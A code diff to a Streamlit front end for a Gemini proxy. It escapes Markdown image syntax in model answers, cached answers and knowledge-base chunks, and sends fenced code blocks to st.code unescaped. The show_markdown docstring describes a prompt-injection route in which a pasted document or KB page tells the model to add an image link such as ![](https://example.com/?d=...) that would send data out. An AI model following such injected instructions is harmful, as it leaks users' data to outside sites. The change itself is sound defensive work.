@@ -4,6 +4,7 @@ Run the API first:   uvicorn main:app --reload
 Then run this:       streamlit run ui.py
 """
 
+import re
 import time
 from datetime import datetime, time as dtime, timedelta, timezone
 from urllib.parse import quote
@@ -162,6 +163,57 @@ def privacy_summary():
         "- This proxy is **not a privacy boundary**. Don't send anything you wouldn't send to Gemini directly.\n"
         "- Everything else runs locally: nothing is uploaded anywhere except the call to the model."
     )
+
+
+# A line that opens or closes a fenced code block: ``` or ~~~ or longer, after any indent,
+# since the code in a list item is indented as far as the item's text
+CODE_FENCE = re.compile(r"( *)(`{3,}|~{3,})(.*)")
+
+
+def split_code_blocks(text):
+    """Split Markdown at its fenced code blocks, into (is_code, text, language) parts.
+
+    A code block's text is the code without its fences, and its language is the first word
+    after the opening fence (None if there is none). A block that is never closed runs to the end.
+    """
+    parts, lines, fence = [], [], None  # fence: (indent, marker, language) of the open block
+    for line in text.split("\n"):
+        m = CODE_FENCE.fullmatch(line)
+        if fence is None:
+            if m and not (m[2][0] == "`" and "`" in m[3]):  # ``` with another ` after it is inline code
+                parts.append((False, "\n".join(lines), None))
+                lines, fence = [], (len(m[1]), m[2], m[3].split()[0] if m[3].strip() else None)
+                continue
+        elif (m and m[2][0] == fence[1][0] and len(m[2]) >= len(fence[1]) and not m[3].strip()
+              and len(m[1]) < fence[0] + 4):  # a fence 4 spaces deeper than the opening one is code
+            parts.append((True, "\n".join(lines), fence[2]))
+            lines, fence = [], None
+            continue
+        else:  # Markdown drops up to as many spaces as the opening fence had
+            line = line[min(fence[0], len(line) - len(line.lstrip(" "))):]
+        lines.append(line)
+    parts.append((fence is not None, "\n".join(lines), fence and fence[2]))
+    return parts
+
+
+def show_markdown(text):
+    """Show an answer, a cached answer or a KB chunk as Markdown, without loading its images.
+
+    The browser fetches a Markdown image as soon as it is shown, so a pasted document or a KB
+    page that tells the model to add `![](https://example.com/?d=...)` could send data to any
+    site. Every image starts with `![`, and escaping the bracket shows it as text instead.
+    Fenced code blocks, in a list too, go to st.code unescaped, since Markdown would show the
+    backslash in them (Rust's `vec![1]`, or an example image). Inline code, indented code
+    blocks and code blocks in a quote still show it.
+    """
+    if "![" not in text:
+        st.markdown(text)
+        return
+    for is_code, part, language in split_code_blocks(text):
+        if is_code:
+            st.code(part, language=language)
+        elif part.strip():
+            st.markdown(part.replace("![", "!\\["))
 
 
 # ------------------------------------------------------------------ sidebar
@@ -335,7 +387,7 @@ with tab_ask:
 
             with st.expander("Prompt (as you typed it)", expanded=False):
                 st.text(item["prompt"])
-            st.markdown(item["text"])
+            show_markdown(item["text"])
             st.caption(
                 "Settings for this request were logged with the request_id above "
                 "(pipeline, cache mode, token counts, cost, latency). The prompt text itself is not logged."
@@ -448,7 +500,7 @@ with tab_cache:
                     f"output tokens {entry['output_tokens'] if entry['output_tokens'] is not None else '-'}"
                 )
                 with left.expander("Cached answer"):
-                    st.markdown(entry["text"])
+                    show_markdown(entry["text"])
                 right.button("Delete", key=f"cache_del_{entry['key']}",
                              on_click=delete_cache_entry, args=(entry["key"],))
  
@@ -600,4 +652,4 @@ with tab_kb:
             for hit in found["hits"]:
                 label = f"{hit['id']} · score {hit['score']:.3f}" + (" · added" if hit["page"] in added else "")
                 with st.expander(label, expanded=True):
-                    st.markdown(hit["text"])
+                    show_markdown(hit["text"])
